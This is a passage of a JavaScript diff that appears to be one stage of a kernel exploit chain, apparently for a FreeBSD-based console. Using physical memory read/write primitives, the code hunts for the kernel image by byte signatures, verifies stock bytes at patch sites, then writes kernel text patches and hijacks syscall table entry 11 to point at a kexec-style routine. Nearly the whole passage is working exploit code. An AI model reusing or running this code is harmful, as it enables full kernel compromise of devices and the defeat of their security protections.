+                var KSIG = [[0,"7f454c4602010109000000000000000002003e000100000010a42682ffffffff"],[16384,"488d34d1488bb900080000488d154ee8a501e8898119004889df4c89febaab00"],[32768,"4001488d35478d51014489fa488d1cc5080000004889dfe8041500004885c049"],[49152,"ba22020000e8361a02004c8d2d8f0e75024c8ba520ffffff4d85f60f8518f8ff"],[65536,"4885ff7409554889e5f08307015dc390554889e54885ff741bb8fffffffff00f"],[81920,"0000e899a80600498b86d0000000496396d80000004803501048837808007405"],[98304,"488d156a2f7600488d4dcc4889df89c6e83bc53900837dcc0074684c89e7e8dd"],[114688,"4c89ff4c89f6ba8c01000089d941b8040000004883c4085b415e415f5dffe090"],[131072,"ffff4889dee8e6d57400488d35f2c07500bf83000000eb20e8a3cf7400488d3d"],[147456,"031349833800740881227fffffffeb07ed257fffffffefba8401000003174803"],[163840,"eb20e8b94f7400488d3df4ffffff4889dee8da557400488d35d04a7500bf1700"],[180224,"0000010f85e0000000488b86700100004889f7488d4ddf4c89f231f6488b8080"],[196608,"554889e54156534c89c383fa03742483fa0475634889dfe8548711004889df48"],[212992,"1b410fb697a2000000498db580000000e88b9a2800488b7d984189c64885ff74"],[229376,"3b4de0750b4883c4185b415e415f5dc3e83b0c69000f0b909090909090909090"],[245760,"00005dc3909090909090909090909090554889e54156534989fe488d3dde3e74"],[262144,"40280fb6480289ca80ca80f64003030fb6c20f45c1d0c0241f0f84e205000048"],[278528,"80f64003030fb6c14c8db417f875ffff4c8d2c17488d55b80f45c64c89f7d0c0"],[294912,"554889e5b8ff0000005dc39090909090554889e541574156415453488b0d7e1d"],[311296,"488d34c8e8970115004889c34c89e74489f6ba1e000000b9603f0000e9160200"],[327680,"e74c89feba9c010000e862d6fdffeb90488d7dc048c745c03c00000048c745c8"],[344064,"7200badd000000e8d497fdff488d05fd802702488b184885db74614c8d25aaff"],[360448,"89059a44ad01e8b50000004885c00f84860000004889c74989c6e82101000048"],[376832,"4db077ac837dc40074a689f181e1ffff1f004885c975994883e8804c39e87790"],[393216,"19000031f6e8b6923100488b4dc84885c90f84c00000004c8b3512c5ac014c8b"],[409600,"488b0b483b4df075074883c4185b5dc3e83b4c66000f0b909090909090909090"],[425984,"554889e58b47708d4c32ff39c873138b477039f0720f8b4770f7d001f0014724"],[442368,"488d4008480f4445c8488908488b03488b4b08488901c7432c01000000488b73"],[458752,"00488b3031c0e8850a2700488b7b50488d355a5f9e01e8c596f9ff41bf160000"],[475136,"000031f64889dae8b4523000488bbde0feffff4889debaf30200004883c710e8"],[491520,"00004c89e7e8165925004c89e7c78578fbffff02000000e8d45e2500488db5cc"],[507904,"83f8040f845f01000083f8150f840c04000083f8160f85e90700004c89e7e8bd"],[524288,"f6e8ba952f00498b0424483b45d0750f4883c4185b415c415d415e415f5dc3e8"],[540672,"7000e809c10b00498b34248b86ec00000083e0fd8986ec000000498b3c248b87"],[557056,"58287510488b4b0848894828498b8424b0000000ff88dc0000004889dfbe0700"],[573440,"c1e2084801d7ba00010000e8b01a2300498bbdb0000000488d15a2bf6f00b992"],[589824,"488d356d806f00bf93020000eb20e8adcf6d00488d3df4ffffff4c89f6e8ced5"],[606208,"c0741f4189dc662e0f1f8400000000003958480f8483000000488b40204885c0"],[622592,"00b9b310000031f6e8b3122e00bf70000000488d3547524901ba02000000e8fd"],[638976,"554889e54157415641554154534883ec18488b87b80100004989fc4885c00f84"],[655360,"5dc049c78788000000ffffffff49c78780000000ffffffff6641c7474effffc7"],[671744,"4c89f74c89fab9c502000031f6e8fe4f2d0041ffcc75e985db7524488d052e82"],[688128,"31f6e809102d0048b80b000000010000004c89f74c89fab92d01000031f64889"],[704512,"fb6d00bf3b0000004c89ea31c0e8de4706000f0be8a70f6c00488d9d30ffffff"],[720896,"488d05d96b98014c89ee488945a84c897db0895db84c8965c0448975c8498b7f"],[737280,"30ffffff754d8b85fcfdffff83f8077526f68510feffff0174178bbd14feffff"],[753664,"00c78578feffff00000000c78538ffffff00000000c7857cfeffff00000000c7853cffffff00000000c78580feffff00000000c78540ffffff00000000c78584feffff00000000c78544ffffff00000000c78588feffff00000000c78548ffffff00000000c7858cfeffff00000000c7854cffffff00000000c78590feffff00000000c78550ffffff00000000c78594feffff00000000c78554ffffff00000000c78598feffff00000000c78558ffffff00000000c7859cfeffff00000000c7855cffffff00000000c785a0feffff00000000c78560ffffff00000000c785a4feffff00000000c78564ffffff00000000c785a8feffff00000000c78568ffffff00000000c785acfeffff00000000c7856cffffff00000000c785b0feffff00000000c78570ffffff00000000c785b4feffff00000000c78574ffffff00000000c785b8feffff00000000c78578ffffff00000000c785bcfeffff00000000c7857cffffff00000000c785c0feffff00000000c7458000000000c785c4feffff00000000c7458400000000c785c8feffff00000000c7458800000000c785ccfeffff00000000c7458c00000000c785d0feffff00000000c7459000000000c785d4feffff00000000c7459400000000c785d8feffff00000000c7459800000000c785dcfeffff00000000c7459c00000000c785e0feffff00000000c745a000000000c785e4feffff00000000c745a400000000c785e8feffff00000000c745a800000000c785ecfeffff00000000c745ac00000000c785f0feffff00000000c745b000000000c785f4feffff00000000c745b400000000c785f8feffff00000000c745b800000000c785fcfeffff00000000c745bc00000000c78500ffffff00000000c745c000000000c78504ffffff00000000c745c400000000c78508ffffff00000000c745c800000000c7850cffffff00000000c745cc0000000048c78550feffff01000000c78510ffffff020000004889b548feffff4c8dad10ffffff48899540feffffba30000000498b76084c89efe828d2110083f8010f84260300004c89ef4c8bad48feffffba300000004c89eee808d2110083f8010f8406030000488bb540feffff488dbd50feffffba30000000e8e7d1110083f8010f84e5020000498b06ba300000008b4804898d14ffffff8b4808898d18ffffff8b480c898d1cffffff8b4810898d20ffffff8b4814898d24ffffff8b4818898d28ffffff8b481c898d2cffffff8b4820898d30ffffff8b4824898d34ffffff8b4828898d38ffffff8b482c898d3cffffff8b4830898d40ffffff8b4834898d44ffffff8b4838898d48ffffff8b483c898d4cffffff8b4840898d50ffffff8b4844898d54ffffff8b4848898d58ffffff8b484c898d5cffffff8b4850898d60ffffff8b48"],[770048,"000000ba02000000e863aefbff488b7dc8e8ea172100eb988b45c4488b4db883"],[786432,"c30fb7f8e897a216008a400b41b6013c0374743c0474263c0a75da488d3dcedb"],[802816,"024869c86766666689c74889ca48c1f92348c1ea3f01d129cf39fe7c134c89ff"],[819200,"ffff488d3547ab9601e8d216f4ff498b4728488dbb70010000ba00040000488b"],[835584,"0000488b4dc009c148894dc041f6c6400f84b0feffff488b45b8488b38488b40"],[851968,"ff4989c14889f88d47ff4898488b04c3488b404048d3f8489949f7fb4939c10f"],[868352,"418d4c050089c8f7f6b80000000039d10f4ed0b0014129d5488945b84585ed7f"],[884736,"0100004189865001000041c786b0010000e8030000e8a6122a00eb86488b45b0"],[901120,"488378280148898d68ffffff0f95c331d2e8fa9f160048c1e307488bb568ffff"],[917504,"0f4883c4485b415c415d415e415f5dc3e83b8c5e000f0b909090909090909090"],[933888,"554889e5488d05b5c296014c8d05f6e90c0248b900000000020000008b0083e0"],[950272,"50f741bc06090000e9a0000000488b4b0849898eb009000084c048c743100000"],[966656,"41837d7c000f84f50000004183bd80000000000f84e70000004c89f7be4c0000"],[983040,"54c9c5f359d1c5e35cd2c5fb58d9c5fb58c0c5f358c9c5eb5ed3c5fb105de0c5"],[999424,"ff83b8a0000000007e1a450fb65807eb18488bb5a8feffff4c8bad78feffff45"],[1015808,"be280000004c89ffe8f3591c00be100000004889dfe8e6591c00488bbdc8feff"],[1032192,"554889e54157415653504c8d3de96f69004c8d35283d0a024889fbbabb000000"],[1048576,"89dfffd0e937ffffff498b5f484885db0f84e30000004d8d77504c8d255ffe09"],[1064960,"feffff3d000200000f84ebfeffffe98f0000003d011300000f84fd0100003d00"],[1081344,"4531c04531c9ff10488b43384c89f74885c07404ffd0eb03ff5308488b3d06ba"],[1097728,"f231c94531c04531c9ff10488b83c00100004c89f74885c07404ffd0eb03ff5308488b3d30d6920189c34885ff741948"],[1114112,"89f2e8b9922600488d3dd2c212024c89f6ba3b010000e83539f9ff4c8d3d7ece"],[1130496,"010000e828f3290085c00f845cffffff4585e47445488bb3c00000004885f674"],[1146880,"41837f30000f84ba000000498d47404c8d25e4d067004c8d2dd3509201488945"],[1163264,"8846048a4306418846058a4305418846068a4304418846078a430b418846088a430a418846098a43094188460a8a43084188460b8a430f4188460c8a430e4188460d8a430d4188460e8a430c4188460f8a4313418846108a4312418846118a4311418846128a43104188461331c04883c4085b415e415f5dc30f1f8000000000"],[1179648,"bf010000004889d64889d3e8503300004889da85c0741a89c3488d3d9f856700"],[1196032,"554889e54157415641554154534883ec1881fe600100000f85a10200000fb747"],[1212416,"c208480393d097000085c0488b83c8970000740e4885c07422b8fffeffff2302"],[1228800,"83fa027278b99d5504804839ce0f84a2000000b97f5510804839ce0f85d90000"],[1245184,"c04c89fee8870a1b0085db0f8468080000488d3daca1660089de31c0e86f0a1b"],[1261568,"686600488d1538686600480f44f031c0e87bca1a0041c7475410000000eb7383"],[1277952,"415d415e415f5dc39090909090909090554889e54157415641554154534883ec1885d248c707000000000f8ec1010000"],[1294336,"0fb65a01488b8d38ffffffc1e3034883c2020f84930000000fb681a200000083"],[1310720,"b81b0000004139cd0f8fb800000066837b0c00b8160000000f85a80000004963"],[1327104,"94000000488d3d8d8965004c89ee31c0e87bca1900b809000000488b55b0eb02"],[1343488,"d2909090909090909090909090909090554889e5415741564154538b46504989"],[1359872,"89442430488b83a80000004883c044486300488d15172265004c89ffb9f80100"],[1376256,"8b84b7b80000004189df4983c6044431e04131c78984b7d00000004489bcb7d4"],[1392640,"498b0e488b51284883c12848894a30eb234c89f74c89fee8b4000000eb23498b"],[1409024,"304585c90f8e990f000048b900000000000800004821c10f84860f00004989fd"],[1425408,"880200004c89fae84400000083f816740485c075288bb3a40000004883c3484c"],[1441792,"85c0752b8b4b304c8d73200f1f440000ffc14c89f74889de894b30e8f0752b00"],[1458176,"401881a0300400007fffffffb808000000488bbdb8feffffe9eafbffffe82e4c"],[1474560,"3b4dd00f85760d00004881c4980100005b415c415d415e415f5dc3488b45a831"],[1490944,"4c8d2d0912160241837d00007415488d051b121602bb2d0000008338000f844b"],[1507328,"140085c0751c41ffc64539e67d14488b75c84983c7104c89ef4885f675a2eb02"],[1523712,"050000004883c4085b415c415d415e415f5dc390909090909090909090909090"],[1540096,"ba3713000089c3e844b9f2ff83e3cf4c89e74c89fab91313000031f683cb10e8"],[1556480,"3a0f00000fb7020fb7c009f0410186f4300000488b074883780800488b501074"],[1572864,"554889e5488bb930010000e86032230085c0740431c05dc3e833082a0031c985"],[1589248,"148d040248ffc04889050a8d040248898310010000e99e00000048c700000000"],[1605632,"0485380000003d01080000440f4cf8488d0d72af0a024c8975900fb747204989"],[1622016,"6683b920010000017510488d35e8c46100eb2f488d1d860e5d02488b0b483b4d"],[1638400,"f64c89fae807901e00498b86c8000000488b8d70ffffff4c89fa31f68a80a000"],[1654784,"eb0cc5ea58c9c5fa59c9c5fa5cc15b415e5dc390909090909090909090909090"],[1671168,"89da31c0e8e787f7ff0f0b9090909090554889e583fe01742585f6753e488d05"],[1687552,"488d1597e46000b98c00000031f64889c3e8facf1d0049837e2800742d488d3d"],[1703936,"6c898df0feffffc78574feffff000000008b4870898df4feffffc78578feffff"],[1720320,"b81c0000004885f60f84cc04000066c7460220005dc38b4f2481f90100004073"],[1736704,"87f6ff0f0be8b64f5c00450fb78dc4000000498b364d63c4488d3de6ffffff4c"],[1753088,"ffbb0040000031ffb90040000041b80000000041b9010000005041546a00ffb0"],[1769472,"004989d94889fee844a8000085c00f85f3000000498b4718488b004885c04989"],[1785856,"ffffa900020000898be8000000751c4585ff742fff8bec000000753e8b83e800"],[1802240,"74564189cd4989d7498d7e70488d15c8555f00b9a20200004889759831f64c89"],[1818624,"ff41f6c002488b00488945d04c8b6708752d498dbc24f8000000488d15af215f"],[1835008,"f6c1010f8527ffffff4889dfe86ff6e8ffe91affffff662e0f1f840000000000"],[1851392,"488b3539db0002488d3d8da85e0031c0e87bca11004c8d1578a85e0031db488d"],[1867776,"4c89e74c89f24489e931f6e8b0121b00488b9b880000004885db0f8427020000"],[1884160,"000066c745b4010089459ce8005004004885c00f842f03000048c74028000000"],[1900544,"488901757848890d3c788701eb6f4839c80f84c50000004889ca488b094839c1"],[1916928,"0000e8e9d20500f745a400000200750a4c89ff31f6e826d30500498b3f488d15"],[1933312,"ff740fe888d003004989c44885c07505eb554531e40fbe3be813ca030084c074"],[1949696,"89f74489e6ba18000000b9000c0000ff5308488b45d0410fb64d004c8b30448b6028498b06488b1cc84c392b741a488bb800080000488d15cc258701488d34c8"],[1966080,"5e5dc3e8488c4e000f0b909090909090554889e5e86755180065488b04250000"],[1982464,"00b9bf00000031f6e8b3521900488b7b08488b43204839c70f84990000004c8d"],[1998848,"83ff01740e6683ff0f74088b0a018bcc000000b900010000038bbc000000898b"],[2015232,"bf0040000041b900400000ba0201000049c7c0ffffffff31c94c89ee48891c24"],[2031616,"5c0031c0e8777de5ff488b7dc04885ff740c488d35e70c3301e8c296e1ff488d"],[2048000,"ff418d04c26bc03c4401c86bc03c4401c083f9650f42fa8d840780a35e8d4863"],[2064384,"c513468d0c1a31cd89d94489ca09c131ef89ddc1c21a21c521f109e9488bac24"],[2080768,"059b0e5602448a6d10448b9df4feffff31c9a9ff3f00000f85350300004180fd"]];
+                var KPRE = {"d1179403647":[0],"d3509882184":[1],"d2370306368":[2],"d139962":[3],"d1962902856":[4],"d2582118400":[5],"d1779797320":[6],"d1291815244":[7],"d2303262719":[8],"d2202604291":[9],"d3118997739":[10],"d251723776":[11],"d3850979413":[12,18,26,39,57,63,73,96],"d3054453019":[13],"d1977634107":[14],"d3277651968":[15],"d3054446656":[16],"d54589056":[17],"d3358887240":[19],"d4270410983":[20],"d3719954546":[21],"d1150944649":[22],"d2893525069":[23],"d822083609":[24],"d1208716104":[25],"d138448200":[27],"d814434304":[28],"d4130406400":[29],"d2303459328":[30],"d251984003":[31],"d2512054518":[32],"d166199408":[33],"d276113496":[34],"d1208541889":[35],"d1832226120":[36],"d1092580544":[37],"d280213760":[38],"d3343499357":[40],"d1291290956":[41],"d166262321":[42],"d3204476411":[43],"d3641019720":[44],"d4294967088":[45],"d2022033152":[46],"d3120562176":[47],"d4172746691":[48],"d3362342914":[49],"d2370371583":[50],"d2336751616":[51],"d3247000063":[52],"d88902977":[53],"d1090519041":[54],"d678986568":[55],"d3296937999":[56],"d3158439760":[58],"d2088600385":[59],"d4089825620":[60],"d2696446975":[61],"d10430":[62],"d3506429833":[64],"d1040187390":[65],"d1170223429":[66],"d1170813426":[67],"d3119051401":[68],"d3892314113":[69],"d813663041":[70],"d2315536008":[71],"d447":[72],"d55052482":[74],"d1912797827":[75],"d4270410944":[76],"d1207985768":[77],"d1581342017":[78],"d22722063":[79],"d7096":[80],"d148":[81],"d2425393362":[82],"d807683209":[83],"d3099034763":[84],"d1208912713":[85],"d3380954416":[86],"d648":[87],"d729137285":[88],"d2692814912":[89],"d265309499":[90],"d153980236":[91],"d3229941780":[92],"d5":[93],"d1259450":[94],"d3898":[95],"d33852692":[97],"d3704068":[98],"d549028710":[99],"d4203302134":[100],"d3938782443":[101],"d3224492681":[102],"d2534772040":[103],"d4035807596":[104],"d7352":[105],"d268433031":[106],"d1073789951":[107],"d3649652992":[108],"d11141119":[109],"d2302760564":[110],"d3237364223":[111],"d251773430":[112],"d959810376":[113],"d1290242380":[114],"d3345350656":[115],"d1963034952":[116],"d3924295680":[117],"d3893327103":[118],"d2302998409":[119],"d3905117534":[120],"d12564736":[121],"d1946288003":[122],"d4194495":[123],"d3224436828":[124],"d76366335":[125],"d2370180037":[126],"d1443797765":[127]};
+                var KX_KPB = 0, kHit = null, kProbed = 0, kT0 = Date.now();
+                (function(){
+
+                  var STRIDE = 0x200000, NPR = 200;
+                  var SPAN = STRIDE * NPR, LIMIT = SPAN * 2;
+                  var kRounds = 0;
+                  for (var r0 = 0; r0 < LIMIT && !KX_KPB; r0 += SPAN) {
+                    if ((RA.cap_blocks - RA.cursor) < 60) {
+                      CK("KX0-HUNT-VA", "stopped at " + h32(r0)
+                         + ": VA budget down to "
+                         + (RA.cap_blocks - RA.cursor) + " blocks");
+                      break;
+                    }
+                    var ds = [], ps = [];
+                    for (var j = 0; j < NPR; j++) {
+                      var ph = r0 + j * STRIDE;
+                      if (ph >= LIMIT) break;
+                      ps.push(ph); ds.push(dOf(ph));
+                    }
+                    if (!ds.length) break;
+                    kRounds++;
+                    var RH = reaim(ds, "khunt");
+                    if (!RH.OK) {
+                      CK("KX0-HUNT-ERR", "reaim failed at " + h32(r0)
+                         + " after " + kProbed + " probes: " + RH.ERR);
+                      return;
+                    }
+                    for (var j2 = 0; j2 < ps.length && !KX_KPB; j2++) {
+                      var bs2 = RH.va.add32(j2 * 0x10000);
+                      kProbed++;
+                      var dv = p.read4(bs2) >>> 0;
+                      var cands = KPRE["d" + dv];
+                      if (!cands) continue;
+                      for (var ci = 0; ci < cands.length; ci++) {
+                        var row = KSIG[cands[ci]];
+                        var want = row[1], nb = want.length / 2;
+                        if (rdB(bs2, 0, nb) !== want) continue;
+                        if (ps[j2] < row[0]) continue;
+                        KX_KPB = ps[j2] - row[0];
+                        kHit = "page " + h32(ps[j2]) + " carries the "
+                             + nb + "-byte signature of rva "
+                             + h32(row[0]) + " => KPB " + h32(KX_KPB);
+                        break;
+                      }
+                    }
+                  }
+                })();
+                CK("KX0-HUNT", kProbed + " pages probed on a 2 MiB grid "
+                   + "in " + (Date.now() - kT0) + " ms ; VA "
+                   + RA.cursor + "/" + RA.cap_blocks + " ; "
+                   + (kHit ? kHit : "NO MATCH"));
+                if (!KX_KPB) throw "the kernel image was not located";
+
+                var KX_TXT = 0;
+
+                var kxc = {};
+                function kxMap1(ph, tag){
+                  var pgn = Math.floor(ph / 65536);
+                  if (kxc["o" + pgn])
+                    return { ok: true, va: kxc["o" + pgn],
+                             off: ph - pgn * 65536 };
+                  var Rm = reaim([dOf(pgn * 65536)], tag);
+                  if (!Rm.OK) return { ok: false, err: Rm.ERR };
+                  kxc["o" + pgn] = Rm.va;
+                  return { ok: true, va: Rm.va, off: ph - pgn * 65536 };
+                }
+                function rdB(base, off, n){
+                  var out = "";
+                  for (var k = 0; k < n; k++) {
+                    var a2 = off + k;
+                    var d = p.read4(base.add32(a2 & ~3)) >>> 0;
+                    out += ("0" + ((d >>> ((a2 & 3) * 8)) & 0xff)
+                            .toString(16)).slice(-2);
+                  }
+                  return out;
+                }
+
+                function kxPhys(s2, what){
+                  var hi = s2.slice(0, s2.length - 8);
+                  var lo = parseInt(s2.slice(-8), 16) >>> 0;
+                  if (hi !== RA.DMAP_HI)
+                    throw what + " " + s2 + " is not a DMAP pointer "
+                        + "for this boot (" + RA.DMAP_HI + ")";
+                  return lo;
+                }
+                function kxQ(ph, tag){
+                  var m = kxMap1(ph, tag);
+                  if (!m.ok) throw tag + ": " + m.err;
+                  if ((m.off & 7) !== 0 || m.off > 0xfff8)
+                    throw tag + ": qword at a bad page offset";
+                  return { lo: p.read4(m.va.add32(m.off)) >>> 0,
+                           hi: p.read4(m.va.add32(m.off + 4)) >>> 0 };
+                }
+                function kxFrame(hi, lo, mask){
+                  return (hi & 0xfffff) * 4294967296
+                       + ((lo & mask) >>> 0);
+                }
+
+                RA.KX.step = "direct";
+                var all = [];
+                for (var si = 0; si < KX_SITES.length; si++)
+                  all.push([KX_SITES[si][0], KX_SITES[si][1], "site"]);
+                for (var ii = 0; ii < KX_INV.length; ii++)
+                  all.push([KX_INV[ii][0], KX_INV[ii][1], "inv"]);
+                var kxMaxRva = 0;
+                for (var mr = 0; mr < all.length; mr++)
+                  if (all[mr][0] > kxMaxRva) kxMaxRva = all[mr][0];
+                CK("KX1-KPB", "kernel physical base " + h32(KX_KPB)
+                   + " ; rva -> phys is a direct add ; " + all.length
+                   + " target rows ; highest rva " + h32(kxMaxRva));
+                function kxPhysOf(rva){
+                  if (!(rva >= 0) || rva > 0x2000000) return -1;
+                  return KX_KPB + (rva >>> 0);
+                }
+
+                RA.KX.step = "batch";
+                var pset = {}, plist = [];
+                for (var a5 = 0; a5 < all.length; a5++) {
+                  var ph5 = kxPhysOf(all[a5][0]);
+                  if (ph5 < 0) continue;
+                  var n5 = all[a5][1] === null
+                           ? 8 : all[a5][1].length / 2;
+                  if (Math.floor(ph5 / 65536)
+                      !== Math.floor((ph5 + n5 - 1) / 65536))
+                    throw "site " + h32(all[a5][0])
+                        + " straddles a 64 KiB page";
+                  var pb5 = Math.floor(ph5 / 65536) * 65536;
+                  if (!pset["p" + pb5]) {
+                    pset["p" + pb5] = 1; plist.push(pb5); }
+                }
+                plist.sort(function(x, y){ return x - y; });
+                var dl = [];
+                for (var d5 = 0; d5 < plist.length; d5++)
+                  dl.push(dOf(plist[d5]));
+                CK("KX5-BATCH", "one reaim for " + plist.length
+                   + " pages: " + plist.map(h32).join(" "));
+                var RB = reaim(dl, "kxbatch");
+                if (!RB.OK) throw "batched map FAILED: " + RB.ERR;
+                CK("KX6-BATCH-OK", plist.length + " pages at "
+                   + RB.va_s + " with " + RB.ndesc
+                   + " descriptors, kmax " + h32(RB.kmax));
+                var pidx = {};
+                for (var q5 = 0; q5 < plist.length; q5++)
+                  pidx["p" + plist[q5]] = q5;
+                function kxBase(ph6){
+                  var pb6 = Math.floor(ph6 / 65536) * 65536;
+                  return { bs: RB.va.add32(pidx["p" + pb6] * 0x10000),
+                           o: ph6 - pb6 };
+                }
+
+                RA.KX.step = "compare";
+                var good = 0, bad = 0, skipped = 0, badtxt = [], dump = [];
+                for (var c5 = 0; c5 < all.length; c5++) {
+                  var rva5 = all[c5][0], want5 = all[c5][1];
+                  if (want5 === null) { skipped++;
+                    dump.push(h32(rva5) + "=computed-at-write-time");
+                    continue; }
+                  var pp5 = kxPhysOf(rva5);
+                  if (pp5 < 0) { skipped++;
+                    dump.push(h32(rva5) + "=no-PDE"); continue; }
+                  var B5 = kxBase(pp5);
+                  var got5 = rdB(B5.bs, B5.o, want5.length / 2);
+                  var m5 = (got5 === want5);
+                  if (m5) good++; else { bad++;
+                    badtxt.push(h32(rva5) + " want " + want5
+                                + " got " + got5); }
+                  dump.push(h32(rva5) + "@" + h32(pp5) + "=" + got5
+                            + (m5 ? "" : "!!"));
+                }
+                RA.KX.good = good; RA.KX.bad = bad;
+                RA.KX.skipped = skipped;
+                RA.KX.ok = (bad === 0 && good > 0);
+                CK("KX7-STOCK", good + " site(s) hold their STOCK "
+                   + "bytes, " + bad + " differ, " + skipped
+                   + " not checkable"
+                   + (bad ? ("  ||  " + badtxt.join("  |  ")) : ""));
+                CK("KX8-ROWS", dump.join(" "));
+                CK("KX9-VERDICT", RA.KX.ok
+                   ? ("ALL " + good + " checkable sites are stock. "
+                      + "The kernel is UNPATCHED and every address "
+                      + "was walked for THIS boot.")
+                   : ("NOT clean: " + bad + " differ. Do not write."));
+
+                RA.KXW = { rows: [], ok: false };
+                var SYSENT_RVAS = { "17837440": 1, "17837448": 1,
+                                    "17837484": 1 };
+                if (!RA.KX.ok) {
+                  CK("KXW-REFUSED", "the stock check did not pass "
+                     + "-- NOTHING was written");
+                } else {
+                  function wrSite(rva, post, label){
+
+                    var ph = kxPhysOf(rva);
+                    if (ph < 0) return { rva: h32(rva), ERR: "no PDE" };
+                    var BB2 = kxBase(ph);
+                    var bs = BB2.bs, o = BB2.o, n = post.length / 2;
+                    var cur = rdB(bs, o, n);
+                    var R2 = { rva: h32(rva), phys: h32(ph), label: label,
+                               was: cur, want: post };
+                    if (cur === post) { R2.ok = true; R2.store = "already";
+                                        R2.got = cur; return R2; }
+                    var fst = -1, lst = -1;
+                    for (var ci2 = 0; ci2 < n; ci2++)
+                      if (cur.substr(ci2 * 2, 2) !== post.substr(ci2 * 2, 2)) {
+                        if (fst < 0) fst = ci2;
+                        lst = ci2;
+                      }
+                    var L = lst - fst + 1;
+                    var sa = o + fst;
+                    R2.run = "+" + fst + " len " + L;
+                    if (L === 3 || L > 4) {
+                      R2.ERR = "changed run of " + L + " bytes has no single "
+                             + "store -- REFUSED"; R2.ok = false; return R2; }
+                    if ((sa >> 6) !== ((sa + L - 1) >> 6)) {
+                      R2.ERR = "the run crosses a 64-byte line -- REFUSED";
+                      R2.ok = false; return R2; }
+                    var val = 0;
+                    for (var bi2 = L - 1; bi2 >= 0; bi2--)
+                      val = ((val * 256)
+                             + parseInt(post.substr((fst + bi2) * 2, 2), 16));
+                    val = val >>> 0;
+                    var ad = bs.add32(sa);
+                    if (L === 1) { p.write1(ad, val); R2.store = "write1"; }
+                    else if (L === 2) { p.write2(ad, val); R2.store = "write2"; }
+                    else { p.write4(ad, val); R2.store = "write4"; }
+                    R2.stored = h32(val);
+                    R2.got = rdB(bs, o, n);
+                    R2.ok = (R2.got === post);
+                    return R2;
+                  }
+                  function wrDword(rva, val, label){
+                    var ph = kxPhysOf(rva);
+                    if (ph < 0) return { rva: h32(rva), ERR: "no PDE" };
+                    var BB3 = kxBase(ph);
+                    var bs = BB3.bs, o = BB3.o;
+                    var cur = p.read4(bs.add32(o)) >>> 0;
+                    if (cur !== (val >>> 0)) p.write4(bs.add32(o), val >>> 0);
+                    var got = p.read4(bs.add32(o)) >>> 0;
+                    return { rva: h32(rva), phys: h32(ph), label: label,
+                             want: h32(val), was: h32(cur), got: h32(got),
+                             ok: (got === (val >>> 0)) };
+                  }
+
+                  var SY_CALL = 0x1102d88, NOSYS_RVA = 0x1c0710;
+                  var KEXEC_RVA = 0x170a56;
+                  var spp = kxPhysOf(SY_CALL);
+                  if (spp < 0) throw "sysent has no PDE";
+                  var SB = kxBase(spp);
+                  var sbase = SB.bs, soff = SB.o;
+                  var s_lo = p.read4(sbase.add32(soff)) >>> 0;
+                  var s_hi = p.read4(sbase.add32(soff + 4)) >>> 0;
+
+                  if (s_hi !== 0xffffffff)
+                    throw "sysent[11].sy_call " + hx(s_hi, s_lo)
+                        + " is not a kernel pointer";
+                  KX_TXT = (s_lo - NOSYS_RVA) >>> 0;
+                  if ((KX_TXT & 0xfff) !== 0)
+                    throw "derived kernel VA base "
+                        + hx(0xffffffff, KX_TXT) + " is not page aligned";
+                  if ((KX_TXT >>> 0) < 0x82200000)
+                    throw "derived kernel VA base "
+                        + hx(0xffffffff, KX_TXT) + " is below the link base";
+                  RA.KXW.sysent_stock = hx(s_hi, s_lo);
+                  RA.KXW.kbase_va = hx(0xffffffff, KX_TXT);
+                  RA.KXW.slide = h32((KX_TXT - 0x82200000) >>> 0);
+                  RA.KXW.sysent_is_nosys = true;
+                  CK("KXW0-SYSENT", "sysent[11].sy_call stock "
+                     + hx(s_hi, s_lo) + " is NOSYS => kernel VA base "
+                     + hx(0xffffffff, KX_TXT) + " (slide "
+                     + RA.KXW.slide + ")");
+
+                  var wok = 0, wbad = 0;
+                  for (var kxWi = 0; kxWi < KX_SITES.length; kxWi++) {
+                    var kxWr = KX_SITES[kxWi][0];
+                    var wp = KX_SITES[kxWi][2];
+                    if (wp === null) continue;
+                    if (SYSENT_RVAS["" + kxWr]) continue;
+                    var W1 = wrSite(kxWr, wp, "text");
+                    RA.KXW.rows.push(W1);
+                    if (W1.ok) wok++; else wbad++;
+                  }
+                  CK("KXW1-TEXT", wok + " text patch(es) read back "
+                     + "exactly, " + wbad + " did not");
+
+                  var kexLo = (KX_TXT + KEXEC_RVA) >>> 0;
+                  p.write8(sbase.add32(soff),
+                           new int64(kexLo, 0xffffffff));
+                  var g_lo = p.read4(sbase.add32(soff)) >>> 0;
+                  var g_hi = p.read4(sbase.add32(soff + 4)) >>> 0;
+                  RA.KXW.sy_call = { want: hx(0xffffffff, kexLo),
+                    got: hx(g_hi, g_lo),
+                    ok: (g_hi === 0xffffffff && g_lo === kexLo) };
+                  var Wn = wrDword(0x1102d80, 2, "sy_narg");
+                  var Wt = wrDword(0x1102dac, 1, "sy_thrcnt");
+                  RA.KXW.rows.push(Wn); RA.KXW.rows.push(Wt);
+                  CK("KXW2-SYSENT", "sy_call " + RA.KXW.sy_call.got
+                     + " ok=" + RA.KXW.sy_call.ok + " | sy_narg "
+                     + Wn.was + "->" + Wn.got + " ok=" + Wn.ok
+                     + " | sy_thrcnt " + Wt.was + "->" + Wt.got
+                     + " ok=" + Wt.ok);
+
+                  try {
+                    var KEV = alloc(8 * 1024 * 1024);
+                    var kv8 = KEV.u8, kvs = 0;
+                    for (var kxKi = 0; kxKi < kv8.length; kxKi += 64)
+                      kvs += kv8[kxKi];
+                    for (var kj = 0; kj < kv8.length; kj += 64)
+                      kv8[kj] = 1;
+                    CK("KXW3-EVICT", "streamed " + (kv8.length >> 20)
+                       + " MiB of our own WB memory after the writes "
+                       + "(sum " + kvs + ")");
+                  } catch (kvE) {
+                    CK("KXW3-EVICT", "eviction threw: " + kvE); }
+
+                  var vok = 0, vbad = 0, vtxt = [];
+                  for (var kxVi = 0; kxVi < KX_SITES.length; kxVi++) {
+                    var kxVr = KX_SITES[kxVi][0];
+                    var vp = KX_SITES[kxVi][2];
+                    if (vp === null) continue;
+                    var vpp = kxPhysOf(kxVr);
+                    if (vpp < 0) continue;
+                    var VB = kxBase(vpp);
+                    var vg = rdB(VB.bs, VB.o, vp.length / 2);
+                    if (kxVr === 4357616) RA.KXW.JLE = (vg === vp);
+                    if (vg === vp) vok++;
+                    else { vbad++; vtxt.push(h32(kxVr) + " want " + vp
+                                             + " got " + vg); }
+                  }
+                  var vs_lo = p.read4(sbase.add32(soff)) >>> 0;
+                  var vs_hi = p.read4(sbase.add32(soff + 4)) >>> 0;
+                  var syOK = (vs_hi === 0xffffffff && vs_lo === kexLo);
+                  RA.KXW.after_evict = { ok: vok, bad: vbad,
+                    sy_call: syOK, detail: vtxt };
